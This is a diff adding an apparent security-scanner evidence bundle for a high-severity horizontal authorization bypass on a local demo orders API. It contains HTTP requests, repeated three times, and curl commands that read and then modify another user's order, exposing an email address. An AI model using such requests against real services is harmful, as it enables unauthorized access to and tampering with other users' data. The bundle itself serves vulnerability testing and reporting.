@@ -1,0 +1,84 @@
+# AegisOps evidence bundle
+# Finding: Horizontal authorization bypass: authenticated user reads another user's object
+# Severity: high · Check: authz-boundary
+# Bundle sha256: 134486611049292d18ae837f36af52b661d9c5abaab9c1e1d86f06c3c631de75
+
+GET http://127.0.0.1:8765/api/orders/1002 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Cookie: __Host-session=demo-session
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"id": 1002, "email": "bob@example.com", "item": "lamp", "total": 87, "state": "placed", "owner": "bob"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/orders/1002 -H 'Cookie: __Host-session=demo-session'
+
+GET http://127.0.0.1:8765/api/orders/1002 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Cookie: __Host-session=demo-session
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"id": 1002, "email": "bob@example.com", "item": "lamp", "total": 87, "state": "placed", "owner": "bob"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/orders/1002 -H 'Cookie: __Host-session=demo-session'
+
+GET http://127.0.0.1:8765/api/orders/1002 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Cookie: __Host-session=demo-session
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"id": 1002, "email": "bob@example.com", "item": "lamp", "total": 87, "state": "placed", "owner": "bob"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/orders/1002 -H 'Cookie: __Host-session=demo-session'
+
+PUT http://127.0.0.1:8765/api/orders/1002 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Cookie: __Host-session=demo-session
+Content-Type: application/json
+
+{"item": "lamp", "total": 87}
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"updated": true}
+
+--- reproducible curl ---
+curl -i -X PUT http://127.0.0.1:8765/api/orders/1002 -H 'Cookie: __Host-session=demo-session' -H 'Content-Type: application/json' --data '{"item": "lamp", "total": 87}'
+
